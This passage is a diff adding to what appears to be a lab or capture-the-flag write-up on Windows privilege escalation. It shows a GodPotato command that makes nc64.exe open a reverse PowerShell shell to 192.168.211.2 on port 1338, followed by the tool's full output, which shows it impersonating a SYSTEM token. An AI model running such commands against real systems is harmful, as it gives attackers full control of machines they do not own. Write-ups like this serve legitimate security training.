@@ -480,6 +480,34 @@ listening on [any] 1338 ...
 So to start ill open another listener
 
 ```python
-
+PS C:\ProgramData> .\GodPotato-NET4.exe -cmd 'powershell -c C:\ProgramData\nc64.exe -e powershell 192.168.211.2 1338'
+.\GodPotato-NET4.exe -cmd 'powershell -c C:\ProgramData\nc64.exe -e powershell 192.168.211.2 1338'
+[*] CombaseModule: 0x140708276994048
+[*] DispatchTable: 0x140708279714328
+[*] UseProtseqFunction: 0x140708278773808
+[*] UseProtseqFunctionParamCount: 6
+[*] HookRPC
+[*] Start PipeServer
+[*] CreateNamedPipe \\.\pipe\cceeac64-884c-4129-83dc-90426912f9d3\pipe\epmapper
+[*] Trigger RPCSS
+[*] DCOM obj GUID: 00000000-0000-0000-c000-000000000046
+[*] DCOM obj IPID: 0000e802-0548-ffff-ab92-b33729fe8fbe
+[*] DCOM obj OXID: 0x3bcd8553ff34b813
+[*] DCOM obj OID: 0x68422903aa4ace72
+[*] DCOM obj Flags: 0x281
+[*] DCOM obj PublicRefs: 0x0
+[*] Marshal Object bytes len: 100
+[*] UnMarshal Object
+[*] Pipe Connected!
+[*] CurrentUser: NT AUTHORITY\NETWORK SERVICE
+[*] CurrentsImpersonationLevel: Impersonation
+[*] Start Search System Token
+[*] PID : 1004 Token:0x588  User: NT AUTHORITY\SYSTEM ImpersonationLevel: Impersonation
+[*] Find System Token : True
+[*] UnmarshalObject: 0x80070776
+[*] CurrentUser: NT AUTHORITY\SYSTEM
+[*] process start with pid 6552
 ```
+
+Then ill send the connection using godpo
 
